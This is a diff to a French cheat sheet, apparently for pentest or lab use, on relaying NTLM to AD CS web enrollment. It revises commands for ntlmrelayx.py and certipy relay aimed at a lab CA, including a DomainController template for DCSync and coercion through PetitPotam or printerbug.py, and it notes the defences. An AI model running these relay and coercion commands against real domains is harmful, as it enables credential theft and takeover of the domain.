@@ -39,5 +39,5 @@ sections:
       - "**Parade** : imposer HTTPS et protection étendue sur `/certsrv`, signer SMB et LDAP."
   - titre: Outils
     points:
-      - "`ntlmrelayx.py -t http://ca.domaine.lab/certsrv/certfnsh.asp --adcs --smb-server-port 445`"
-      - "`certipy relay -target http://ca.domaine.lab`"
+      - "`ntlmrelayx.py -t http://ca01.domaine.lab/certsrv/certfnsh.asp -smb2support --adcs` — `--template <modèle>` pour autre chose que `Machine` ; le port SMB est `--smb-port`, `--no-smb-server` si le 445 est déjà pris. Coerciter un admin (`printerbug.py`, PetitPotam) vers l'hôte de l'attaquant."
+      - "`certipy relay -target https://ca01.domaine.lab -template DomainController` quand on relaye le compte machine d'un DC (certificat de DC → DCSync), sinon `certipy relay -target https://ca01.domaine.lab` pour un utilisateur ; déclencher avec `PetitPotam.py` ou `printerbug.py`."
